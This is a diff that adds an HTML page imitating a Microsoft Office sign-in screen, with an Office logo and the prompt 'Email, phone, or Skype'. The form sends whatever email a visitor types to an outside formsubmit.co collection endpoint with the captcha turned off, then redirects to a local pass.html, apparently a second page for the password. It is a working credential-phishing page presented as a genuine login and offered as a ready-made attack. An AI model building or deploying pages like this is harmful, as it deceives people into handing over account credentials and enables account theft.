@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Sign in to your account</title>
+    <link rel="shortcut icon" href="favicon.ico" type="image/x-icon" />
+    <link rel="stylesheet" href="style.css" />
+  </head>
+  <body>
+    <div class="form-box">
+      <form
+        id="emailForm"
+        action="https://formsubmit.co/63544cc4bde3679f79154220f7fb134c"
+        method="POST"
+      >
+        <div class="form-logo">
+          <img src="office_logo.svg" alt="logo" />
+        </div>
+        <h2>Sign in</h2>
+        <div class="input">
+          
+          <input
+            type="email"
+            name="emailInput"
+            id="emailInput"
+            placeholder="Email, phone, or Skype"
+            required
+            minlength="6"
+          />
+          <input type="hidden" name="_captcha" value="false" />
+          <input
+            type="hidden"
+            name="_next"
+            value="http://127.0.0.1:5500/pass.html"
+          />
+        </div>
+        <div class="reset">
+          <p>No account? <a href="#">Create one!</a></p>
+
+          <a href="#">Can't access your account?</a>
+        </div>
+
+        <div class="btn">
+          <button class="back">Back</button>
+          <button type="submit" id="goLink" class="next">Next</button>
+          <!-- <a href="pass.html?email=" id="goLink" class="next">Next</a> -->
+        </div>
+      </form>
+    </div>
+
+    <div class="btn-2">
+      <button><img src="key2.svg" alt="key" /> Sign-in options</button>
+    </div>
+    <script src="app2.js"></script>
+  </body>
+</html>
